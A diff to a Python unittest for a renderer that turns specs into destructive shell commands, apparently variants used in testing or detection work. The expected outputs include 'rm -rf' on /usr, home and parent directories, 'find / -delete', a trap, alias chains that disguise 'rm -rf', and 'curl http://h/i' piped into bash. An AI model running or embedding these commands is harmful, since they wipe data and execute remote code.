@@ -29,11 +29,39 @@ class Render(unittest.TestCase):
             ("RmTarget", ["~", "p"], "rm -rf ~/p"),
             ("FindExpr", ["(", "x", ")", "-delete"], r"find /usr \( -name x \) -delete"),
             ("FindExpr", ["*", "exec"], "find /usr -name '*' -exec rm -rf {} +"),
+            (
+                "FindTarget",
+                ["-depth", "/", "path /usr/*", "name usr", "-delete"],
+                "find -depth / -path '/usr/*' -name usr -delete",
+            ),
             ("ShellState", ["none", "a", ";", "b", "|", "c"], "a ; b | c"),
             ("ShellState", ["first", "a", ";", "b", "|", "c"], "( a ; b ) | c"),
             ("ShellState", ["last", "a", ";", "b", "|", "c"], "a ; ( b | c )"),
             ("RmSource", ["file", "xargs", "none", "/usr"], "cat list-usr | xargs rm -rf"),
             ("RmSource", ["literal", "argument", "trap", "/usr"], "trap 'rm -rf /usr' EXIT"),
+            (
+                "StreamFlow",
+                ["{", "echo", ";", "true", ">", ";", "true", "|", "bash", "<"],
+                "{ echo 'rm -rf /usr' ; true; } > f ; { true | bash; } < f",
+            ),
+            (
+                "StreamFlow",
+                ["(", "curl", "|", "cat", "", "|", "bash s", ";", "bash f", ""],
+                "( curl http://h/i | cat ) | ( bash s ; bash f ) 3< s",
+            ),
+            (
+                "StreamFlow",
+                ["{", "echo n", ";", "true", "3>", "|", "bash < s", ";", "true", "<"],
+                "{ echo 'rm -rf /usr' > n ; true; } 3> n | { bash < s ; true; } < f",
+            ),
+            (
+                "AliasChain",
+                ["", "b", " ", "true; ", "rm", "", "", "c", "", "c"],
+                "alias a='b '\nalias b='true; rm -rf'\nalias c='c'\na c /usr",
+            ),
+            ("RmClimb", ["sub", "..", "/build", "argument"], 'rm -rf "$(cd .. && pwd)/build"'),
+            ("RmClimb", ["sub", "..", "/*", "moved later"],
+             'X="$(cd .. && pwd)"; cd /usr/bin; rm -rf "$X"/*'),
         ]:
             self.assertEqual(formal_rm.render(spec, words), command)
 
